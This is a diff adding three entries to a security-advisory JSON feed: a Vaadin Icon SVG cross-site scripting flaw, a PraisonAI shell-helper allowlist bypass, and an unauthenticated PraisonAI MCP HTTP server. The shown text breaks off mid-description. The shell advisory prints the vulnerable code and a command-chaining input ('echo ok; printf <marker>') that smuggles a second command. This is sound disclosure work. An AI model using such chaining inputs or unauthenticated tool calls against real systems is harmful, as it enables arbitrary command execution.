@@ -1,5 +1,5 @@
 {
-  "generatedAt": "2026-12-18T21:34:07.726Z",
+  "generatedAt": "2026-12-19T03:47:40.263Z",
   "count": 1000,
   "advisories": [
     {
@@ -21746,6 +21746,668 @@
       "epss": 0.0069
     },
     {
+      "id": "CVE-2026-136173",
+      "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+      "cve": "CVE-2026-136173",
+      "cwe": "CWE-79",
+      "sev": "low",
+      "summary": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property",
+      "description": "Cross-site scripting in Vaadin Icon. <vaadin-icon src> fetches an SVG and renders its markup with Lit unsafeSVG without sanitization, so SVG event-handler attributes execute script in the application origin when the application binds src to attacker-influenced data. Flow SvgIcon (src constructors, setSrc) reaches the same sink. Full advisory and mitigation: https://vaadin.com/security/cve-2026-136173",
+      "publishedAt": "2026-12-18T23:21:04Z",
+      "updatedAt": "2026-12-18T23:21:14Z",
+      "url": "https://github.com/advisories/GHSA-4j9p-q6f9-vmwg",
+      "references": [
+        "https://github.com/vaadin/web-components/security/advisories/GHSA-4j9p-q6f9-vmwg",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-136173",
+        "https://github.com/vaadin/web-components/pull/13398",
+        "https://github.com/vaadin/web-components/commit/06800444c9ef333c72e0c8bd40b2fa91b211a072",
+        "https://github.com/vaadin/web-components/commit/19668fe818e89121e4f1c6dde5e811297cc83438",
+        "https://github.com/vaadin/web-components/commit/26d510a1868ae6ea0d4a32419ae1af04100cd213",
+        "https://github.com/vaadin/web-components/commit/4273ff1aa439387e26555f66a3e7ddde04c95aee",
+        "https://github.com/vaadin/web-components/commit/953831fe28b91c340dc3aa4fdc351667869fa8e9",
+        "https://github.com/vaadin/web-components/commit/9993fbbccc5b5e1b1f8ef382181f2816f5d4ed86",
+        "https://github.com/vaadin/web-components/commit/c8106bbd1e199a47f6b6d77355d537efba2afc85",
+        "https://github.com/vaadin/web-components/commit/e21d0698bfce557beaca87b64e034242f4f33bac",
+        "https://vaadin.com/security/cve-2026-136173"
+      ],
+      "patchUrls": [
+        "https://github.com/vaadin/web-components/pull/13398",
+        "https://github.com/vaadin/web-components/commit/06800444c9ef333c72e0c8bd40b2fa91b211a072",
+        "https://github.com/vaadin/web-components/commit/19668fe818e89121e4f1c6dde5e811297cc83438",
+        "https://github.com/vaadin/web-components/commit/26d510a1868ae6ea0d4a32419ae1af04100cd213",
+        "https://github.com/vaadin/web-components/commit/4273ff1aa439387e26555f66a3e7ddde04c95aee",
+        "https://github.com/vaadin/web-components/commit/953831fe28b91c340dc3aa4fdc351667869fa8e9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.2.0",
+          "le": "24.2.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.3.0",
+          "le": "24.3.21",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.4.0",
+          "lt": "24.4.29",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.5.0",
+          "le": "24.5.15",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.6.0",
+          "le": "24.6.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.7.0",
+          "lt": "24.7.20",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.8.0",
+          "le": "24.8.17",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.9.0",
+          "lt": "24.9.27",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.10.0",
+          "lt": "24.10.15",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.2.0",
+          "le": "25.2.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.3.0",
+          "lt": "25.3.6",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.2.0",
+          "le": "24.2.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.3.0",
+          "le": "24.3.21",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.4.0",
+          "lt": "24.4.29",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.5.0",
+          "le": "24.5.15",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.6.0",
+          "le": "24.6.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.7.0",
+          "lt": "24.7.20",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.8.0",
+          "le": "24.8.17",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.9.0",
+          "lt": "24.9.27",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.10.0",
+          "lt": "24.10.15",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.2.0",
+          "le": "25.2.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.3.0",
+          "lt": "25.3.6",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.2.0",
+          "le": "24.2.12",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.3.0",
+          "le": "24.3.20",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.4.0",
+          "lt": "24.4.29",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.5.0",
+          "le": "24.5.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.6.0",
+          "le": "24.6.12",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.7.0",
+          "lt": "24.7.20",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.8.0",
+          "le": "24.8.16",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.9.0",
+          "lt": "24.9.27",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "24.10.0",
+          "lt": "24.10.15",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "25.2.0",
+          "le": "25.2.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-icons-flow",
+          "ge": "25.3.0",
+          "lt": "25.3.6",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.2.0",
+          "le": "24.2.9",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.3.0",
+          "le": "24.3.22",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.4.0",
+          "lt": "24.4.22",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.5.0",
+          "le": "24.5.12",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.6.0",
+          "le": "24.6.11",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.7.0",
+          "lt": "24.7.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.8.0",
+          "le": "24.8.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.9.0",
+          "lt": "24.9.23",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "24.10.0",
+          "lt": "24.10.11",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "25.1.0",
+          "le": "25.1.14",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "25.2.0",
+          "le": "25.2.17",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/icon",
+          "ge": "25.3.0",
+          "lt": "25.3.6",
+          "id": "CVE-2026-136173",
+          "ghsaId": "GHSA-4j9p-q6f9-vmwg",
+          "cve": "CVE-2026-136173",
+          "cwe": "CWE-79",
+          "sev": "low",
+          "note": "Cross-Site Scripting in Vaadin Icon via an SVG Loaded Through the src Property"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0068
+    },
+    {
       "id": "CVE-2026-49289",
       "ghsaId": "GHSA-5cjr-mxj5-wmrx",
       "cve": "CVE-2026-49289",
@@ -28598,6 +29260,44 @@
       "epss": 0.0055
     },
     {
+      "id": "CVE-2026-57133",
+      "ghsaId": "GHSA-5jv7-2mjm-h6qj",
+      "cve": "CVE-2026-57133",
+      "cwe": "CWE-78",
+      "sev": "high",
+      "summary": "npm PraisonAI utility shell safe-command wrapper allowlist bypass via shell chaining",
+      "description": "## Summary\n\nThe published npm package `praisonai` ships `dist/tools/utility-tools.js`, which exports a `shell(command)` helper described in source as:\n\n```text\nExecute shell command (safe version - read-only commands)\n```\n\nThe helper attempts to enforce a safe read-only command allowlist by checking only the first whitespace-delimited token:\n\n```ts\nconst safeCommands = ['ls', 'cat', 'head', 'tail', 'wc', 'grep', 'find', 'echo', 'date', 'pwd', 'which'];\nconst firstWord = command.split(/\\s+/)[0];\n\nif (!safeCommands.includes(firstWord)) {\n    return { success: false, error: `Command not allowed: ${firstWord}` };\n}\n```\n\nIt then passes the entire original string to Node `child_process.exec()`:\n\n```ts\nconst { stdout, stderr } = await execAsync(command, { timeout: 5000 });\n```\n\nBecause `exec()` runs the command through a shell, a command string that starts with an allowed command can append a second non-allowlisted command with shell metacharacters. For example, direct `printf <marker>` is rejected, but `echo ok; printf <marker>` is accepted and executes `printf`.\n\nThis bypasses the helper's safe-command policy and allows arbitrary shell commands to run with the PraisonAI process privileges when an application, agent, or integration exposes this helper to lower-trust users, prompts, model output, or plugin/tool input.\n\nThe PoV is deterministic and local-only. It installs only the npm package, runs harmless marker commands, and does not contact any live service after installation.\n\n## Technical Details\n\n`utility-tools.shell()` authorizes one token but executes the full shell string.\n\nSource-head implementation:\n\n```ts\nexport async function shell(command: string): Promise<ToolResult<string>> {\n    // Only allow safe read-only commands\n    const safeCommands = ['ls', 'cat', 'head', 'tail', 'wc', 'grep', 'find', 'echo', 'date', 'pwd', 'which'];\n    const firstWord = command.split(/\\s+/)[0];\n\n    if (!safeCommands.includes(firstWord)) {\n        return { success: false, error: `Command not allowed: ${firstWord}` };\n    }\n\n    try {\n        const { exec } = await import('child_process');\n        const { promisify } = await import('util');\n        const execAsync = promisify(exec);\n\n        const { stdout, stderr } = await execAsync(command, { timeout: 5000 });\n        return { success: true, data: stdout || stderr };\n    } catch (error: any) {\n        return { success: false, error: error.message ?? String(error) };\n    }\n}\n```\n\nThe published `npm:praisonai@1.7.1` dist ",
+      "publishedAt": "2026-06-18T14:26:54Z",
+      "updatedAt": "2026-12-19T00:52:21Z",
+      "url": "https://github.com/advisories/GHSA-5jv7-2mjm-h6qj",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-5jv7-2mjm-h6qj",
+        "https://github.com/MervinPraison/PraisonAI/commit/6b4b59fbe71a74983626c7a0cf7e10c47cd004f9",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.62",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57133",
+        "https://github.com/advisories/GHSA-5jv7-2mjm-h6qj"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/6b4b59fbe71a74983626c7a0cf7e10c47cd004f9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.5.1",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57133",
+          "ghsaId": "GHSA-5jv7-2mjm-h6qj",
+          "cve": "CVE-2026-57133",
+          "cwe": "CWE-78",
+          "sev": "high",
+          "note": "npm PraisonAI utility shell safe-command wrapper allowlist bypass via shell chaining"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0054
+    },
+    {
       "id": "CVE-2026-115868",
       "ghsaId": "GHSA-2q44-jvmf-fqjp",
       "cve": "CVE-2026-115868",
@@ -30239,6 +30939,44 @@
       ],
       "kev": false,
       "epss": 0.0053
+    },
+    {
+      "id": "CVE-2026-57139",
+      "ghsaId": "GHSA-j4f3-55x4-r6q2",
+      "cve": "CVE-2026-57139",
+      "cwe": "CWE-306",
+      "sev": "critical",
+      "summary": "npm PraisonAI MCPServer exposes unauthenticated HTTP tools/call",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports a TypeScript `MCPServer` that can expose tools, resources, and prompts over an HTTP JSON-RPC transport with:\n\n```ts\nawait server.start({ port: 3000 });\n```\n\nThe HTTP transport has no authentication or authorization path. `MCPServerConfig` does not expose an auth/security setting, `startHttp()` ignores the `Authorization` header, and every POST request is parsed and forwarded directly to `handleRequest()`. That request handler dispatches sensitive MCP methods such as `tools/call`, `resources/read`, and `prompts/get`.\n\nThe implementation also calls `this.httpServer.listen(port)` without a host argument. In Node.js this binds to the unspecified address; the local PoV observed `{ address: \"::\", family: \"IPv6\" }`, making the service reachable on all interfaces on systems where the port is exposed.\n\nThis lets any network client that can reach the HTTP port list tools and invoke registered server-side tools without credentials. Supplying `Authorization: Bearer invalid` makes no difference.\n\n## Technical Details\n\n`MCPServerConfig` exposes server metadata, tools/resources/prompts, stdio, port, and logging. It does not expose an auth token, authorization policy, `MCPSecurity` instance, authorization callback, or loopback-only option:\n\n```text\nsrc/praisonai-ts/src/mcp/server.ts\n  57: export interface MCPServerConfig {\n  63:     tools?: MCPServerTool[];\n  65:     resources?: MCPResource[];\n  67:     prompts?: MCPPrompt[];\n  69:     stdio?: boolean;\n  73:     port?: number | null;\n  75:     logging?: boolean;\n```\n\n`handleRequest()` dispatches sensitive MCP methods directly:\n\n```text\nsrc/praisonai-ts/src/mcp/server.ts\n  203: async handleRequest(request: MCPRequest): Promise<MCPResponse> {\n  219:     case 'tools/call':\n  220:       result = await this.handleToolCall(params);\n  225:     case 'resources/read':\n  226:       result = await this.handleResourceRead(params);\n  231:     case 'prompts/get':\n  232:       result = await this.handlePromptGet(params);\n```\n\nThe tool dispatcher invokes the registered handler:\n\n```text\nsrc/praisonai-ts/src/mcp/server.ts\n  285: private async handleToolCall(params?: any): Promise<any> {\n  288:   const tool = this.tools.get(name);\n  298:   const result = await tool.handler(args ?? {});\n```\n\nThe HTTP server parses every POST body and forwards it to `handleRequest()` with no 